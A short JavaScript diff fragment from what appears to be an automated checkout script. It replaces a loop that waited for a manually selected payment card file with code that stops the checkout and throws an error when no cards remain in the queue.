-        logger(`Still waiting for card selection... (${checkCount * 2}s elapsed)`, 'debug', { indent: 3 });
-      }
-
-      if (fs.existsSync(selectedCardFile)) {
-        try {
-          const cardData = JSON.parse(fs.readFileSync(selectedCardFile, 'utf-8'));
-          fs.unlinkSync(selectedCardFile);
-          try { fs.unlinkSync(pendingPaymentFile); } catch {}
-          clearInterval(checkInterval);
-          logger('Card selection received', 'success', { indent: 2 });
-          resolve(cardData);
-        } catch {
-          logger('Error reading selected card data', 'error', { indent: 2 });
-        }
-      }
-    }, 2000);
-  });
+  // No cards in queue — manual intervention is disabled
+  try { if (fs.existsSync(pendingPaymentFile)) fs.unlinkSync(pendingPaymentFile); } catch {}
+  logger('No cards available in queue — manual intervention is disabled, stopping checkout', 'warning', { indent: 2 });
+  throw new Error('NO_CARDS_IN_QUEUE');
 }
 
